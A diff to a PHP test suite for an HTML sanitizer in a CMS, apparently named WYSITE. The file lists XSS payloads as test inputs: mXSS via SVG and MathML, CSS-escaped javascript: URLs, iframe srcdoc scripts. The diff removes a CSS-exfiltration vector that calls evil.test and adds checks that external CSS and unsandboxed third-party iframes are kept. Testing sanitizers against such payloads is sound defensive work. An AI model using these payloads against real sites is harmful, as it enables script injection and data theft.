@@ -215,7 +215,7 @@ $t->test('SitePath rejects traversal, dot-prefix edit/, .htaccess, .php, double 
     }
 });
 
-$t->test('Sanitizer neutralizes mXSS, script/event XSS, SVG-in-PDF object, CSS exfil, and WYSITE marker injection', static function (): void {
+$t->test('Sanitizer neutralizes mXSS, script/event XSS, SVG-in-PDF object, CSS script vectors, and WYSITE marker injection', static function (): void {
     $vectors = [
         '<p onclick="alert(1)">Hi</p><script>alert(2)</script>',
         '<noscript><p title="</noscript><img src=x onerror=alert(1)>"></noscript>',
@@ -223,8 +223,14 @@ $t->test('Sanitizer neutralizes mXSS, script/event XSS, SVG-in-PDF object, CSS e
         '<a href="javascript:alert(1)">Click</a>',
         '<object type="application/pdf" data="evil.svg"></object>',
         '<p style="background:url(javascript:alert(1));color:red">Text</p>',
-        '<div><style>input[value^="a"] { background: url(https://evil.test/x); }</style><p>Text</p></div>',
         '<style>body { background: expression(alert(1)); } .ok { color: #222; }</style>',
+        '<style>.x { background: url(\\6a avascript:alert(1)); }</style>',
+        '<style>.x { b: \\3c /style\\3e \\3c script\\3e alert(1)\\3c /script\\3e }</style>',
+        '<svg><style><img src=x onerror=alert(1)></style></svg>',
+        '<math><mtext><table><mglyph><style><img src=x onerror=alert(1)></style></mglyph></table></mtext></math>',
+        '<math><annotation-xml encoding="text/html"><style><img src=x onerror=alert(1)></style></annotation-xml></math>',
+        '<iframe src="javascript:alert(1)"></iframe><iframe src="assets/evil.svg"></iframe>',
+        '<iframe src="https://example.org/" srcdoc="<script>alert(1)</script>"><img src=x onerror=alert(1)></iframe>',
         '<!-- WYSITE:META title="Injected" --><p>Safe</p>',
     ];
 
@@ -238,7 +244,8 @@ $t->test('Sanitizer neutralizes mXSS, script/event XSS, SVG-in-PDF object, CSS e
         TestRunner::assertNotContains('<script', strtolower($clean), '<script leaked');
         TestRunner::assertNotContains('javascript:', strtolower($clean), 'javascript: leaked');
         TestRunner::assertNotContains('evil.svg', strtolower($clean), 'non-PDF object leaked');
-        TestRunner::assertNotContains('evil.test', strtolower($clean), 'external CSS url leaked');
+        TestRunner::assertNotContains('srcdoc', strtolower($clean), 'srcdoc leaked');
+        TestRunner::assertNotContains('evil.svg', strtolower($clean), 'same-site SVG frame leaked');
         TestRunner::assertNotContains('expression(', strtolower($clean), 'CSS expression leaked');
         TestRunner::assertNotContains('WYSITE:META', $clean, 'WYSITE marker comment injection leaked');
     }
@@ -257,6 +264,40 @@ $t->test('Sanitizer neutralizes mXSS, script/event XSS, SVG-in-PDF object, CSS e
     TestRunner::assertContains('url(https://cdn.example.com/bg.jpg)', $fidelity);
     TestRunner::assertContains('calendar.google.com/calendar/embed', $fidelity);
     TestRunner::assertSame($fidelity, Sanitizer::html($fidelity), 'Fidelity output must be stable');
+
+    // 1.x fidelity rules: styling and structure are never removed. <style> (byte-for-byte, external url() and
+    // @import included), stylesheet links, iframes from any external host (unaltered: no sandbox injected),
+    // external objects, SVG links/markers/filters and MathML all survive in fragments.
+    $style = "<style>@import url(https://fonts.example.net/f.css);\n.hero > h1 { background: url(https://cdn.example.net/a.jpg) no-repeat; color: #123; }</style>";
+    TestRunner::assertSame($style, Sanitizer::html($style), '<style> must survive byte-for-byte');
+    $rich = '<link rel="stylesheet" href="https://cdn.example.net/x.css">'
+        . '<iframe src="https://www.example-calendar.net/embed?id=1" width="400" height="300" title="Cal"></iframe>'
+        . '<iframe src="about.html"></iframe>'
+        . '<object data="https://media.example.net/clip.mp4" type="video/mp4"></object>'
+        . '<svg viewBox="0 0 10 10"><defs><marker id="m"><path d="M0 0L1 1"/></marker><filter id="f"><feGaussianBlur stdDeviation="2"/></filter></defs>'
+        . '<a href="https://example.org/"><rect width="5" height="5" filter="url(#f)"/></a></svg>'
+        . '<math><mfrac><mi>a</mi><mn>2</mn></mfrac></math>'
+        . '<meta itemprop="name" content="Thing"><title>T</title>';
+    $richClean = Sanitizer::html($rich);
+    foreach (['<link rel="stylesheet" href="https://cdn.example.net/x.css">', 'www.example-calendar.net/embed?id=1', 'src="about.html"',
+        'media.example.net/clip.mp4', '<marker id="m">', '<fegaussianblur', '<a href="https://example.org/">', '<mfrac>', 'itemprop="name"'] as $kept) {
+        TestRunner::assertContains($kept, $richClean === '' ? '' : (str_contains($kept, '<fe') ? strtolower($richClean) : $richClean), 'Fragment must keep ' . $kept);
+    }
+    TestRunner::assertNotContains('sandbox', $richClean, 'Sanitizer must not add attributes to author iframes');
+    TestRunner::assertSame($richClean, Sanitizer::html($richClean), 'Rich fidelity output must be stable');
+
+    // Absolute URLs to this site's own host are same-origin: only pages may be framed, only PDFs embedded.
+    Sanitizer::setSiteHosts(['church.example']);
+    $own = Sanitizer::html('<iframe src="https://church.example/assets/x.svg"></iframe><iframe src="https://church.example/events/"></iframe>'
+        . '<object data="//church.example/a.svg"></object><object data="https://church.example/a.pdf"></object>');
+    TestRunner::assertNotContains('x.svg', $own);
+    TestRunner::assertNotContains('a.svg', $own);
+    TestRunner::assertContains('church.example/events/', $own);
+    TestRunner::assertContains('church.example/a.pdf', $own);
+    Sanitizer::setSiteHosts([]);
+
+    // A WYSITE marker can't be forged in a fragment; ordinary comments are dropped (1.x behaviour).
+    TestRunner::assertSame('<p>a</p>', Sanitizer::html('<!-- WYSITE:BEGIN x --><p>a</p><!-- note -->'));
 
     // Allowlisted plugin script survives in full document sanitization while rogue script is stripped
     $doc = '<!doctype html><html><head><script src="/evil.js"></script></head><body><p>Hi</p><script src="../assets/plugins/gallery/gallery.js" data-wysite-asset="gallery" defer></script></body></html>';
